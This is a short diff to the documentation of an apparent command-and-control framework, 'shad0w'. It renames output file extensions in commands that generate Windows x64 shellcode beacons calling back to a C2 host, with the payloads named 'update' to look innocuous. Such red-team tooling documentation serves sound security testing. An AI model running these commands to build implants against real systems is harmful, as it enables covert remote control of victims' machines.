@@ -206,13 +206,13 @@ shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.psh
 Generate a secure static beacon in ShellCode format. Size: 661664 bytes
 
 ```
-shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.raw
+shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.bin
 ```
 
 Generate a secure staged beacon in ShellCode format. Size:  336080 bytes
 
 ```
-shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f raw -o update-staged.raw
+shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f raw -o update-staged.bin
 ```
 
 # Setting Up the C2
